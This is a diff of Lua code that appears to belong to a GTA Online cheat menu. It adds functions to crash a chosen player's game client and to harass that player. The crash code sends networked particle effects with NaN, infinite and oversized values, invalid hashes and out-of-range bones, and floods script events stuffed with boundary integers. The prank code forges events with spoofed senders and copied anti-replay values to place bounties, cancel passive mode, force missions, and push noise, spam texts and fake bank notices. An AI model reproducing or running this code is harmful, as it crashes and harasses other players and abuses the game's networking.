+        -- B 极值毒化：NaN / Inf / ±3.4e38 缩放 + 超大偏移
+        local nan = 0.0 / 0.0
+        local inf = 1.0 / 0.0
+        local scales = { nan, inf, -inf, 1e12, -1e12, 1e20, -1e20, 1e30, -1e30, 3.4e38, -3.4e38 }
+        for i = 1, 180 do
+            local s = scales[((i - 1) % #scales) + 1]
+            local off = 1e6 * (1 + (i % 4))
+            if nLoop > 0 then
+                local fx = loadedLoop[((i - 1) % nLoop) + 1]
+                crash7PtfxUse(fx.dict)
+                if crash7PtfxLoop(fx.name, tped, off, -off, off, s) ~= 0 then
+                    created = created + 1
+                end
+            end
+            if nOnce > 0 and i % 2 == 0 then
+                local fx = loadedOnce[((i / 2 - 1) % nOnce) + 1]
+                crash7PtfxUse(fx.dict)
+                if crash7PtfxOnce(fx.name, pos.x + off, pos.y - off, pos.z + 1.0, s) then
+                    created = created + 1
+                end
+            end
+            if i % 4 == 0 then
+                wipeBatch()
+                Script.Yield(5)
+            end
+        end
+        Script.Yield(30)
+
+        -- C 非法哈希：合法资产 + 不存在特效名 / 不存在资产 + 合法特效名
+        local badDict = "crash_ptfx_dict_"
+        local badFx = "crash_ptfx_fx_"
+        for i = 1, 96 do
+            if i % 2 == 0 and nLoop > 0 then
+                local fx = loadedLoop[((i / 2 - 1) % nLoop) + 1]
+                crash7PtfxUse(fx.dict)
+                if crash7PtfxOnce(badFx .. tostring(i), pos.x, pos.y, pos.z + 1.0, 1.0) then
+                    created = created + 1
+                end
+            elseif nLoop > 0 then
+                local fx = loadedLoop[((i - 1) % nLoop) + 1]
+                crash7PtfxUse(badDict .. tostring(i))
+                if crash7PtfxLoop(fx.name, tped, 0.0, 0.0, 0.2, 1.0) ~= 0 then
+                    created = created + 1
+                end
+            end
+            if i % 8 == 0 then
+                wipeBatch()
+                Script.Yield(5)
+            end
+        end
+        Script.Yield(30)
+
+        -- D 非法骨骼：网络循环特效绑越界骨骼索引
+        if nLoop > 0 then
+            for i = 1, 72 do
+                local fx = loadedLoop[((i - 1) % nLoop) + 1]
+                local bone = CRASH_PTFX_BONES[((i - 1) % #CRASH_PTFX_BONES) + 1]
+                crash7PtfxUse(fx.dict)
+                if crash7PtfxBone(fx.name, tped, bone, 1.0 + (i % 3)) ~= 0 then
+                    created = created + 1
+                end
+                if i % 6 == 0 then
+                    wipeBatch()
+                    Script.Yield(5)
+                end
+            end
+        end
+        Script.Yield(50)
+        wipeBatch()
+
+        if created == 0 then return false, "PTFX 创建全部失败" end
+        return true, "PTFX 已发 " .. tostring(created) .. " 个 / 本地清理 " .. tostring(wiped) .. " 次"
+    end
+
+    ------------------------------------------------------------------ 21. 持续洪泛崩溃（保留原实现）
+    -- 约 8 秒持续 240 发/秒（每轮 12 发 + 20ms 间隔），跨过菜单 4 秒隔离窗口继续压队列。
+    local CRASH5_SE_HASHES = {
+        -1604421397, -375628860, 323285304, -642704387, 1103127469, 1450115979,
+        -830063381, -901348601, -1638522928, -1496371358, -11681548, -503325966,
+        1840946429, 259469385, -330501227, 996099702, 800157557, 968269233,
+        1517551547, -337848027, -1704545346, 57493695, 1655503526, 109434679,
+        -1906536929, 1649541577, -1773335296, -1321657966, -1253241415, 1669592503,
+    }
+    local CRASH5_X = {
+        -2147483648, 2147483647, 65535, 65534, -1, 0, 1, 255, 256,
+        2143289344, -8388608, 8388607, 2139095040, -1082130432,
+        99999, 100000, 32768, 16384, 8192, 4096, 2048, 1024, 512, 3, 2,
+        -65536, 4294967295, 0x7FFFFFFF, 0xDEADBEEF, 968269233,
+    }
+    local function crash5Args(h, sender, slots, seed)
+        local n = tonumber(slots) or 64
+        if n < 4 then n = 4 end
+        local b = tonumber(seed) or 0
+        local args = { h, sender, -1 }
+        local m = #CRASH5_X
+        for i = 4, n do
+            args[i] = CRASH5_X[((i * 7 + b) % m) + 1]
+        end
+        return args
+    end
+    local function crash5Send(bits, args)
+        local ok = pcall(function() GTA.TriggerScriptEvent(bits, args) end)
+        if ok then return 1 end
+        return 0
+    end
+    local function crashSeSustain(pid)
+        local pos = getTargetPos(pid)
+        if not pos then return false, "目标无效" end
+        local bits = playerBits(pid)
+        local myId = crash7LocalPid()
+        local nh = #CRASH5_SE_HASHES
+        local sent = 0
+        for round = 1, 400 do
+            for k = 1, 12 do
+                local h = CRASH5_SE_HASHES[((round + k) % nh) + 1]
+                sent = sent + crash5Send(bits, crash5Args(h, myId, 128, round * 17 + k))
+            end
+            Script.Yield(20)
+        end
+        if sent == 0 then return false, "事件发送失败" end
+        return true, "持续洪泛事件 " .. tostring(sent) .. " 发"
+    end
+
     Crash.handlers = {
         invalidped = function(pid) return crashInvalidPedCrash(pid) end,
         parachute = function(pid) return crashParachute(pid) end,
         playermodel = function(pid) return crashPlayerModel(pid) end,
-        worldobj = function(pid) return crashWorldObject(pid) end,
         animalped = function(pid) return crashAnimalPed(pid) end,
-        animalplayer = function(pid) return crashAnimalPlayer(pid) end,
-        playermix = function(pid) return crashPlayerMix(pid) end,
-        chutemix = function(pid) return crashChuteMix(pid) end,
-        chuteplayer = function(pid) return crashChutePlayer(pid) end,
         cargoplane = function(pid) return crashCargoPlane(pid) end,
         holyv1 = function(pid) return crashHolyV1(pid) end,
         holyv2 = function(pid) return crashHolyV2(pid) end,
-        pedbone = function(pid) return crashPedBone(pid) end,
-        vehhijack = function(pid) return crashVehHijack(pid) end,
-        deluxostack = function(pid) return crashDeluxoStack(pid) end,
-        rocketrain = function(pid) return crashRocketRain(pid) end,
-        medusaboom = function(pid) return crashMedusaBoom(pid) end,
+        poolcrash = function(pid) return crashPoolCrash(pid) end,
+        paraveh = function(pid) return crash7Paraveh(pid) end,
+        paraped = function(pid) return crash7Paraped(pid) end,
+        paraobj = function(pid) return crash7Paraobj(pid) end,
+        hijackveh = function(pid) return crash7Hijackveh(pid) end,
+        pintoggle = function(pid) return crash7Pintoggle(pid) end,
+        pinpool = function(pid) return crash7Pinpool(pid) end,
+        attachloop = function(pid) return crash7Attachloop(pid) end,
+        attachdeep = function(pid) return crash7Attachdeep(pid) end,
+        attachfan = function(pid) return crash7Attachfan(pid) end,
+        attachped = function(pid) return crash7Attachped(pid) end,
+        coordstack = function(pid) return crash7Coordstack(pid) end,
+        scalezero = function(pid) return crash7Scalezero(pid) end,
+        physmass = function(pid) return crash7Physmass(pid) end,
+        angwild = function(pid) return crash7Angwild(pid) end,
+        quatnull = function(pid) return crash7Quatnull(pid) end,
+        slowdrip = function(pid) return crash7Slowdrip(pid) end,
+        jitterstack = function(pid) return crash7Jitterstack(pid) end,
+        typechurn = function(pid) return crash7Typechurn(pid) end,
+        legitmix = function(pid) return crash7Legitmix(pid) end,
+        splitowner = function(pid) return crash7Splitowner(pid) end,
+        sesustain = function(pid) return crashSeSustain(pid) end,
+        ptfx = function(pid) return crash7Ptfx(pid) end,
     }
+end
+
+--==========================================================================
+-- 8.6 恶搞核心（整蛊功能）
+--==========================================================================
+-- 悬赏事件（1517551547）槽位：hash / sender / bits / Target / BountyFlags / Amount /
+-- PAD / FromPed(匿名) / 13 个填充 / AntiReplay1 / AntiReplay2
+-- 反重放值读取自 GSBD_FM_Events 全局（基址 1923118，+8 / +9）
+-- 取消被动模式：OHD 事件（-1552848514）槽位 hash / sender / bits / 0 / token，
+-- 日志实测有效载荷仅 5 槽，将 sender 槽伪造成目标玩家后广播
+Crash.prank = {
+    stats = { total = 0, last = "无", lastTarget = -1 },
+    list = {
+        { id = "bounty", label = "悬赏玩家" },
+        { id = "passive", label = "取消被动模式" },
+        { id = "pizza", label = "去送披萨" },
+        { id = "headtag", label = "头顶2B牌" },
+        { id = "aimblock", label = "无法瞄准我" },
+        { id = "noise", label = "震巨大噪音" },
+        { id = "sms", label = "疯狂垃圾短信" },
+        { id = "banknote", label = "假账通知" },
+    },
+    labels = {},
+    handlers = {},
+    selfOk = false,   -- true 时恶搞允许选中自己/对自己生效（崩溃页不受影响）
+    tags = {},        -- [pid] = true 目标头顶 2B 牌（联网道具实体附着头部，所有玩家可见）
+    tagObjs = {},     -- [pid] = { ped = 目标ped句柄, objs = { {handle=实体, part=部件配置}, ... } }
+    aimBlock = {},    -- [pid] = true 已对目标开启「无法瞄准我」
+    noiseActive = {}, -- [pid] = true 正在对目标循环叠加网络爆炸声（只响不炸）
+    smsActive = {},   -- [pid] = true 正在对目标循环发手机垃圾短信
+    smsIdx = {},      -- [pid] = 下一条要发的短信索引
+    bankActive = {},  -- [pid] = true 正在对目标循环推送假账通知
+    bankIdx = {},     -- [pid] = 下一条要推的假账通知索引
+}
+
+do
+    local Prank = Crash.prank
+    local PrankStats = Prank.stats
+    for _, c in ipairs(Prank.list) do
+        Prank.labels[c.id] = c.label
+    end
+
+    local SE_BOUNTY_HASH = 1517551547
+    local GLOBAL_GSBD_FM_EVENTS = 1923118
+    local BOUNTY_ANTI_REPLAY_1 = GLOBAL_GSBD_FM_EVENTS + 8
+    local BOUNTY_ANTI_REPLAY_2 = GLOBAL_GSBD_FM_EVENTS + 9
+    local BOUNTY_FLAGS = 1
+    local BOUNTY_AMOUNT_DEFAULT = 9000
+    local BOUNTY_AMOUNT_MAX = 10000
+
+    local function prankLocalPlayerId()
+        local id = -1
+        pcall(function() id = GTA.GetLocalPlayerId() end)
+        if type(id) ~= "number" or id < 0 or id > 31 then
+            id = -1
+            pcall(function() id = PLAYER.PLAYER_ID() end)
+        end
+        if type(id) ~= "number" or id < 0 or id > 31 then id = -1 end
+        return id
+    end
+
+    local function readAntiReplay()
+        local a1, a2 = 0, 0
+        pcall(function()
+            if ScriptGlobal ~= nil and ScriptGlobal.GetInt then
+                local v1 = ScriptGlobal.GetInt(BOUNTY_ANTI_REPLAY_1)
+                local v2 = ScriptGlobal.GetInt(BOUNTY_ANTI_REPLAY_2)
+                if type(v1) == "number" then a1 = v1 end
+                if type(v2) == "number" then a2 = v2 end
+            end
+        end)
+        return a1, a2
+    end
+
+    local function prankBounty(pid, amount, anonymous)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        local myId = prankLocalPlayerId()
+        if myId < 0 then return false, "本地玩家ID无效" end
+        amount = math.floor(tonumber(amount) or BOUNTY_AMOUNT_DEFAULT)
+        if amount < 1 then amount = 1 end
+        if amount > BOUNTY_AMOUNT_MAX then amount = BOUNTY_AMOUNT_MAX end
+        local a1, a2 = readAntiReplay()
+        local args = {
+            SE_BOUNTY_HASH, myId, 0,
+            pid, BOUNTY_FLAGS, amount, 0, anonymous and 1 or 0,
+        }
+        for i = 9, 21 do args[i] = 0 end
+        args[22] = a1
+        args[23] = a2
+        local ok = pcall(function() GTA.TriggerScriptEvent(-1, args) end)
+        if not ok then return false, "事件发送失败" end
+        return true, "已悬赏 $" .. tostring(amount) .. (anonymous and "（匿名）" or "")
+    end
+
+    Prank.handlers.bounty = function(pid) return prankBounty(pid, BOUNTY_AMOUNT_DEFAULT, false) end
+    Prank.bounty = prankBounty
+
+    local SE_OHD_PASSIVE_RESET = -1552848514
+    local PASSIVE_SEND_ROUNDS = 3
+
+    local function prankPassive(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        local args = { SE_OHD_PASSIVE_RESET, pid, 0, 0, 0 }
+        for round = 1, PASSIVE_SEND_ROUNDS do
+            local ok = pcall(function() GTA.TriggerScriptEvent(-1, args) end)
+            if not ok and round == 1 then return false, "事件发送失败" end
+            if round < PASSIVE_SEND_ROUNDS then pcall(Script.Yield, 120) end
+        end
+        return true, "已取消被动模式"
+    end
+
+    Prank.handlers.passive = prankPassive
+    Prank.passive = prankPassive
+
+    -- 去送披萨：START_ACTIVITY 事件（1450115979）槽位 hash / sender / bits / 活动ID / 附加参数
+    -- 活动 ID 340 + -1 为披萨配送（Pizza This…）差事参数
+    local SE_START_ACTIVITY_HASH = 1450115979
+    local PIZZA_ACTIVITY_ID = 340
+    local PIZZA_EXTRA_ARG = -1
+    local PIZZA_SEND_ROUNDS = 2
+
+    local function prankPizza(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        local myId = prankLocalPlayerId()
+        if myId < 0 then return false, "本地玩家ID无效" end
+        if pid == myId and not Prank.selfOk then return false, "不能对自己使用" end
+        local bits = 1 << pid
+        local args = { SE_START_ACTIVITY_HASH, myId, 0, PIZZA_ACTIVITY_ID, PIZZA_EXTRA_ARG }
+        for round = 1, PIZZA_SEND_ROUNDS do
+            local ok = pcall(function() GTA.TriggerScriptEvent(bits, args) end)
+            if not ok and round == 1 then return false, "事件发送失败" end
+            if round < PIZZA_SEND_ROUNDS then pcall(Script.Yield, 150) end
+        end
+        return true, "已派发披萨配送任务"
+    end
+
+    Prank.handlers.pizza = prankPizza
+    Prank.pizza = prankPizza
+
+    -- 头顶 2B 牌：真实联网道具实体，附着在目标玩家头部骨骼（SKEL_Head）上，所有玩家可见
+    -- 偏移/旋转沿用 KING.lua 头顶数字道具的附着参数；游戏里没有字母 B 道具（只有数字 0-9）：
+    -- 「2」= prop_mp_num_2；「B」= prop_mp_num_1（竖笔）压进 prop_mp_num_3（右双弧）左侧开口封口拼成，
+    -- 1 离 3 太远看起来就是「1 3」两个字，必须贴近让竖笔把 3 的开口封上；观感不合适直接微调 ox
+    local HEADTAG_PARTS = {
+        { model = "prop_mp_num_2", ox = -0.50, oy = 0.0, oz = 1.7, rx = 0.0, ry = 360.0, rz = 0.0 },
+        { model = "prop_mp_num_1", ox =  0.33, oy = 0.0, oz = 1.7, rx = 0.0, ry = 360.0, rz = 0.0 },
+        { model = "prop_mp_num_3", ox =  0.50, oy = 0.0, oz = 1.7, rx = 0.0, ry = 360.0, rz = 0.0 },
+    }
+    local HEADTAG_HEAD_BONE = "SKEL_Head"
+    local HEADTAG_TICK_MS = 150
+
+    local N_REQUEST_MODEL = 0x963D27A58DF860AC
+    local N_HAS_MODEL_LOADED = 0x98A4EB5D89A0C952
+    local N_SET_MODEL_AS_NO_LONGER_NEEDED = 0xE532F5D78798DAAB
+    local N_GET_ENTITY_BONE_INDEX_BY_NAME = 0xFB71170B7E76ACBA
+    local N_ATTACH_ENTITY_TO_ENTITY = 0x6B9BBD38AB0796DF
+    local N_SET_ENTITY_HAS_GRAVITY = 0x4A4722448F18EEF5
+    local N_SET_ENTITY_COMPLETELY_DISABLE_COLLISION = 0x9EBC85ED0FFFE51C
+    local N_SET_ENTITY_AS_MISSION_ENTITY = 0xAD738C3085FE7E11
+    local N_DETACH_ENTITY = 0x961AC54BF0613F5D
+    local N_DOES_ENTITY_EXIST = 0x7239B21A38F536BA
+    local N_DELETE_ENTITY = 0xAE3CBE5BF394C9C9
+    local N_DELETE_OBJECT = 0x539E0AE3E6634B9F
+    local N_GET_PLAYER_PED_SCRIPT_INDEX = 0x50FAC3A3E030A6E1
+    local N_GET_ENTITY_OF_TYPE_ATTACHED_TO_ENTITY = 0x1F922734E259BD26
+    local N_NETWORK_REQUEST_CONTROL_OF_ENTITY = 0xB69317BF5E782347
+    local N_NETWORK_HAS_CONTROL_OF_ENTITY = 0x01BF60A500E28887
+    local N_OBJ_TO_NET = 0x99BFDC94A603E541
+    local N_SET_NETWORK_ID_CAN_MIGRATE = 0x299EEB23175895FC
+
+    local function nInvokeVoid(hash, ...)
+        if type(Natives) == "table" and Natives.InvokeVoid then pcall(Natives.InvokeVoid, hash, ...) end
+    end
+
+    local function nInvokeBool(hash, ...)
+        if type(Natives) == "table" and Natives.InvokeBool then
+            local ok, v = pcall(Natives.InvokeBool, hash, ...)
+            if ok and (v == true or v == 1) then return true end
+        end
+        return false
+    end
+
+    local function nInvokeInt(hash, ...)
+        if type(Natives) == "table" and Natives.InvokeInt then
+            local ok, v = pcall(Natives.InvokeInt, hash, ...)
+            if ok and type(v) == "number" then return v end
+        end
+        return 0
+    end
+
+    local function headtagNativesReady()
+        return type(Natives) == "table" and Natives.InvokeVoid ~= nil
+            and Natives.InvokeBool ~= nil and Natives.InvokeInt ~= nil
+    end
+
+    local function headtagTargetPed(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return 0 end
+        local h = 0
+        if nativesReady then
+            pcall(function() h = PLAYER.GET_PLAYER_PED_SCRIPT_INDEX(pid) or 0 end)
+        end
+        if type(h) ~= "number" or h == 0 then h = nInvokeInt(N_GET_PLAYER_PED_SCRIPT_INDEX, pid) end
+        if type(h) ~= "number" or h == 0 then
+            h = 0
+            pcall(function()
+                local ped = Players.GetCPed(pid)
+                if ped then h = GTA.PointerToHandle(ped) or 0 end
+            end)
+        end
+        if type(h) ~= "number" or h == 0 then return 0 end
+        return h
+    end
+
+    local function headtagPedPos(ped, pid)
+        local pos = nil
+        if nativesReady then
+            pcall(function() pos = ENTITY.GET_ENTITY_COORDS(ped, true) end)
+        end
+        if pos == nil and pid ~= nil then
+            pcall(function()
+                local cped = Players.GetCPed(pid)
+                if cped and cped.Position then pos = cped.Position end
+            end)
+        end
+        if pos and type(pos.x) == "number" and type(pos.y) == "number" and type(pos.z) == "number"
+            and pos.x == pos.x and pos.y == pos.y and pos.z == pos.z then
+            return { x = pos.x, y = pos.y, z = pos.z }
+        end
+        return nil
+    end
+
+    local headtagTrash = {} -- [句柄] = true：这次没删掉的实体，维护循环里继续重试
+    local HEADTAG_DEL_ATTEMPTS = 3
+    local HEADTAG_CTRL_TRIES = 12
+
+    local function headtagPartHash(part)
+        if not part.hash or part.hash == 0 then
+            local h = 0
+            pcall(function() h = Utils.Joaat(part.model) end)
+            part.hash = (type(h) == "number" and h ~= 0) and h or 0
+        end
+        return part.hash
+    end
+
+    local function headtagQueueTrash(ent)
+        if type(ent) == "number" and ent ~= 0 then headtagTrash[ent] = true end
+    end
+
+    -- 拿回网络控制权：联网对象的所有权可能被迁移到别的客户端，没控制权时 DELETE_ENTITY 会被忽略
+    local function headtagRequestControl(ent, tries)
+        local limit = tries or HEADTAG_CTRL_TRIES
+        for i = 1, limit do
+            if nInvokeBool(N_NETWORK_HAS_CONTROL_OF_ENTITY, ent) then return true end
+            nInvokeVoid(N_NETWORK_REQUEST_CONTROL_OF_ENTITY, ent)
+            Script.Yield(10)
+        end
+        return nInvokeBool(N_NETWORK_HAS_CONTROL_OF_ENTITY, ent)
+    end
+
+    -- 删除部件实体：拿控制权 → 脱离 → 设为使命实体 → 内存指针方式删除（DELETE_ENTITY 接收指针参数，
+    -- 不能直接传句柄）→ 用 DOES_ENTITY_EXIST 验证，还在就换 DELETE_OBJECT 并整体重试
+    local function headtagDeleteObj(ent)
+        if type(ent) ~= "number" or ent == 0 then return true end
+        if not headtagNativesReady() then return false end
+        for attempt = 1, HEADTAG_DEL_ATTEMPTS do
+            if not nInvokeBool(N_DOES_ENTITY_EXIST, ent) then return true end
+            headtagRequestControl(ent)
+            if not nInvokeBool(N_DOES_ENTITY_EXIST, ent) then return true end
+            nInvokeVoid(N_DETACH_ENTITY, ent, true, true)
+            nInvokeVoid(N_SET_ENTITY_AS_MISSION_ENTITY, ent, true, true)
+            pcall(function()
+                if type(Memory) == "table" and Memory.AllocInt and Memory.WriteInt and Memory.Free then
+                    local okMem, mem = pcall(Memory.AllocInt)
+                    if okMem and mem and mem ~= 0 then
+                        pcall(Memory.WriteInt, mem, ent)
+                        pcall(Natives.InvokeVoid, N_DELETE_ENTITY, mem)
+                        if nInvokeBool(N_DOES_ENTITY_EXIST, ent) then
+                            pcall(Natives.InvokeVoid, N_DELETE_OBJECT, mem)
+                        end
+                        pcall(Memory.Free, mem)
+                    end
+                end
+            end)
+            if not nInvokeBool(N_DOES_ENTITY_EXIST, ent) then return true end
+            Script.Yield(30)
+        end
+        return not nInvokeBool(N_DOES_ENTITY_EXIST, ent)
+    end
+
+    local function headtagSweepTrash(budget)
+        if next(headtagTrash) == nil then return false end
+        local list = {}
+        for ent in pairs(headtagTrash) do list[#list + 1] = ent end
+        local tried = 0
+        for i = 1, #list do
+            local ent = list[i]
+            if headtagTrash[ent] then
+                if not nInvokeBool(N_DOES_ENTITY_EXIST, ent) then
+                    headtagTrash[ent] = nil
+                else
+                    if headtagDeleteObj(ent) then headtagTrash[ent] = nil end
+                    tried = tried + 1
+                    if budget and tried >= budget then break end
+                end
+            end
+        end
+        return next(headtagTrash) ~= nil
+    end
+
+    -- 兜底清扫：直接向目标 ped 查询身上还挂着哪些 2B 部件模型的实体（含旧版本/删除失败留下的孤儿），
+    -- 逐个脱离并删除，保证关闭后目标头上一定干净
+    local function headtagSweepAttached(ped)
+        if type(ped) ~= "number" or ped == 0 then return 0 end
+        if not headtagNativesReady() then return 0 end
+        if not nInvokeBool(N_DOES_ENTITY_EXIST, ped) then return 0 end
+        local removed, seen = 0, {}
+        for _, part in ipairs(HEADTAG_PARTS) do
+            local hash = headtagPartHash(part)
+            if hash ~= 0 then
+                for i = 1, 12 do
+                    local ent = nInvokeInt(N_GET_ENTITY_OF_TYPE_ATTACHED_TO_ENTITY, ped, hash)
+                    if type(ent) ~= "number" or ent == 0 or seen[ent] then break end
+                    seen[ent] = true
+                    nInvokeVoid(N_DETACH_ENTITY, ent, true, true)
+                    if not headtagDeleteObj(ent) then headtagQueueTrash(ent) end
+                    removed = removed + 1
+                end
+            end
+        end
+        return removed
+    end
+
+    local function headtagDespawn(pid)
+        local st = Prank.tagObjs[pid]
+        if not st then return false end
+        Prank.tagObjs[pid] = nil
+        if type(st.objs) == "table" then
+            for _, o in ipairs(st.objs) do
+                local h = o.handle or o
+                if not headtagDeleteObj(h) then headtagQueueTrash(h) end
+            end
+        end
+        return true
+    end
+
+    local function headtagUnload(list)
+        for _, hash in ipairs(list) do nInvokeVoid(N_SET_MODEL_AS_NO_LONGER_NEEDED, hash) end
+    end
+
+    local function headtagAttachParts(st, ped)
+        local bone = nInvokeInt(N_GET_ENTITY_BONE_INDEX_BY_NAME, ped, HEADTAG_HEAD_BONE)
+        if bone == -1 then bone = 0 end
+        for _, o in ipairs(st.objs) do
+            local part = o.part
+            nInvokeVoid(N_ATTACH_ENTITY_TO_ENTITY, o.handle, ped, bone,
+                part.ox, part.oy, part.oz, part.rx, part.ry, part.rz,
+                true, true, false, false, 0, true, 0)
+        end
+    end
+
+    local function headtagStateAlive(st)
+        if type(st) ~= "table" or type(st.objs) ~= "table" or #st.objs ~= #HEADTAG_PARTS then return false end
+        for _, o in ipairs(st.objs) do
+            if not nInvokeBool(N_DOES_ENTITY_EXIST, o.handle) then return false end
+        end
+        return true
+    end
+
+    local function headtagSpawn(pid, ped, tries)
+        if type(ped) ~= "number" or ped == 0 then return false, "目标无效" end
+        if Prank.tagObjs[pid] then headtagDespawn(pid) end
+        local pos = headtagPedPos(ped, pid)
+        if not pos then return false, "目标位置无效" end
+
+        local loaded = {}
+        for _, part in ipairs(HEADTAG_PARTS) do
+            local hash = headtagPartHash(part)
+            if hash == 0 then
+                headtagUnload(loaded)
+                return false, "模型哈希无效"
+            end
+            nInvokeVoid(N_REQUEST_MODEL, hash)
+            local wait, limit = 0, tries or 150
+            while wait < limit and not nInvokeBool(N_HAS_MODEL_LOADED, hash) do
+                Script.Yield(10)
+                wait = wait + 1
+            end
+            if not nInvokeBool(N_HAS_MODEL_LOADED, hash) then
+                headtagUnload(loaded)
+                return false, "模型加载失败"
+            end
+            loaded[#loaded + 1] = hash
+        end
+
+        local st = { ped = ped, objs = {} }
+        local spawnZ = pos.z + 1.0
+        for _, part in ipairs(HEADTAG_PARTS) do
+            local obj = 0
+            pcall(function()
+                obj = GTA.CreateObject(part.hash, pos.x, pos.y, spawnZ, true, true) or 0
+            end)
+            if type(obj) ~= "number" or obj == 0 then
+                for _, o in ipairs(st.objs) do
+                    if not headtagDeleteObj(o.handle) then headtagQueueTrash(o.handle) end
+                end
+                headtagUnload(loaded)
+                return false, "实体生成失败"
+            end
+            nInvokeVoid(N_SET_ENTITY_HAS_GRAVITY, obj, false)
+            nInvokeVoid(N_SET_ENTITY_COMPLETELY_DISABLE_COLLISION, obj, true, true)
+            nInvokeVoid(N_SET_ENTITY_AS_MISSION_ENTITY, obj, true, true)
+            -- 锁住网络对象所有权：禁止迁移走，之后关闭功能时才能稳定拿控制权删除
+            local netId = nInvokeInt(N_OBJ_TO_NET, obj)
+            if netId ~= 0 then nInvokeVoid(N_SET_NETWORK_ID_CAN_MIGRATE, netId, false) end
+            st.objs[#st.objs + 1] = { handle = obj, part = part }
+        end
+        headtagAttachParts(st, ped)
+        headtagUnload(loaded)
+        Prank.tagObjs[pid] = st
+        return true
+    end
+
+    local function headtagTick()
+        local tags = Prank.tags
+        local byPid = Prank.tagObjs
+        if type(tags) ~= "table" or type(byPid) ~= "table" then return false end
+        -- 先重试之前没删掉的实体
+        headtagSweepTrash(2)
+        -- 开关已关掉的目标：删掉残留实体
+        for pid in pairs(byPid) do
+            if tags[pid] ~= true then headtagDespawn(pid) end
+        end
+        local busy = next(headtagTrash) ~= nil
+        if next(tags) == nil then return busy end
+        if not headtagNativesReady() then return true end
+        local pids = {}
+        for pid in pairs(tags) do
+            if type(pid) == "number" and pid >= 0 and pid <= 31 then pids[#pids + 1] = pid end
+        end
+        for _, pid in ipairs(pids) do
+            local ped = headtagTargetPed(pid)
+            if ped ~= 0 and not nInvokeBool(N_DOES_ENTITY_EXIST, ped) then ped = 0 end
+            local st = byPid[pid]
+            if ped == 0 then
+                -- 目标 ped 暂不可用（死亡/切换/离开战局）：删旧实体保留开关，ped 恢复后自动重建
+                if st then headtagDespawn(pid) end
+            elseif st and st.ped == ped and headtagStateAlive(st) then
+                headtagAttachParts(st, ped)
+            else
+                if st then headtagDespawn(pid) end
+                local spawned = headtagSpawn(pid, ped, 40)
+                if spawned and tags[pid] ~= true then headtagDespawn(pid) end
+            end
+        end
+        return true
+    end
+
+    local function prankHeadTag(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        local ped = headtagTargetPed(pid)
+        if Prank.tags[pid] then
+            Prank.tags[pid] = nil
+            headtagDespawn(pid)
+            -- 兜底：按模型把该玩家身上挂着的 2B 部件全部清掉（含之前没删干净的残留）
+            headtagSweepAttached(ped)
+            return true, "已关闭头顶 2B 牌"
+        end
+        if not headtagNativesReady() then return false, "natives 未加载" end
+        if ped == 0 then return false, "目标无效" end
+        -- 先清掉目标身上可能残留的旧 2B 部件，避免叠出两套
+        headtagSweepAttached(ped)
+        local ok, msg = headtagSpawn(pid, ped, 200)
+        if not ok then return false, msg or "实体生成失败" end
+        Prank.tags[pid] = true
+        return true, "已开启头顶 2B 牌"
+    end
+
+    Prank.handlers.headtag = prankHeadTag
+    Prank.headtag = prankHeadTag
+
+    function Prank.clearTags()
+        if type(Prank.tagObjs) == "table" then
+            for pid in pairs(Prank.tagObjs) do headtagDespawn(pid) end
+        end
+        Prank.tagObjs = {}
+        if type(Prank.tags) == "table" then
+            for pid in pairs(Prank.tags) do Prank.tags[pid] = nil end
+        end
+        local list = {}
+        for ent in pairs(headtagTrash) do list[#list + 1] = ent end
+        for i = 1, #list do
+            headtagTrash[list[i]] = nil
+            headtagDeleteObj(list[i])
+        end
+    end
+
+    Script.RegisterLooped(function()
+        local any = false
+        local ok, res = pcall(headtagTick)
+        if ok then any = res == true else logErr("头顶 2B 牌维护异常：" .. tostring(res)) end
+        Script.Yield(any and HEADTAG_TICK_MS or 500)
+        return true
+    end)
+
+    -- 无法瞄准我：OHD 隐身事件（-1238213211，复位 -1508425407）槽位 hash / sender / bits / 0 / token
+    -- sender 填本地玩家本人，仅发给目标玩家（1 << pid），让目标客户端把本地玩家当作幽灵/隐身
+    local SE_OHD_INVISIBLE = -1238213211
+    local SE_OHD_INVISIBLE_RESET = -1508425407
+    local AIMBLOCK_SEND_ROUNDS = 3
+
+    local function sendOhdSelf(hash, pid)
+        local myId = prankLocalPlayerId()
+        if myId < 0 then return false end
+        local bits = 1 << pid
+        local args = { hash, myId, 0, 0, 0 }
+        for round = 1, AIMBLOCK_SEND_ROUNDS do
+            local ok = pcall(function() GTA.TriggerScriptEvent(bits, args) end)
+            if not ok and round == 1 then return false end
+            if round < AIMBLOCK_SEND_ROUNDS then pcall(Script.Yield, 120) end
+        end
+        return true
+    end
+
+    local function prankAimBlock(pid)
+        if type(pid) ~= "number" or pid < 0 or pid > 31 then return false, "目标无效" end
+        if pid == prankLocalPlayerId() and not Prank.selfOk then return false, "不能对自己使用" end
+        if Prank.aimBlock[pid] then
+            if not sendOhdSelf(SE_OHD_INVISIBLE_RESET, pid) then return false, "复位事件发送失败" end
+            Prank.aimBlock[pid] = nil
+            return true, "已关闭：对方恢复可瞄准你"
+        end
+        if not sendOhdSelf(SE_OHD_INVISIBLE, pid) then return false, "事件发送失败" end
+        Prank.aimBlock[pid] = true
+        return true, "已开启：对方无法瞄准你"
+    end
+
+    Prank.handlers.aimblock = prankAimBlock
+    Prank.aimblock = prankAimBlock
+
+    -- 震巨大噪音：开关式，不刷任何载具；直接在目标所在位置每 tick 叠加引爆多枚「只响不炸」的联网爆炸——
+    -- GTA.AddExplosion(CExplosionArgs)：NoDamage=true 不掉血、NoFx=true 无火光烟雾、MakeSound=true 有爆炸声、
+    -- IsLocalOnly=false 联网同步给目标客户端；4 种爆炸音效（油罐车/客机/火箭弹/手雷）轮换，每 180ms 叠一波（每波 5 枚），
+    -- 多层爆炸声在目标耳边同时回放叠加 → 震耳欲聋
+    local NOISE_TICK_MS = 180
+    local NOISE_BURST = 5
+    local NOISE_TAG_NAMES = { "EXP_TAG_TANKER", "EXP_TAG_PLANE", "EXP_TAG_ROCKET", "EXP_TAG_GRENADE" }
+    local noiseSeq = 0
+
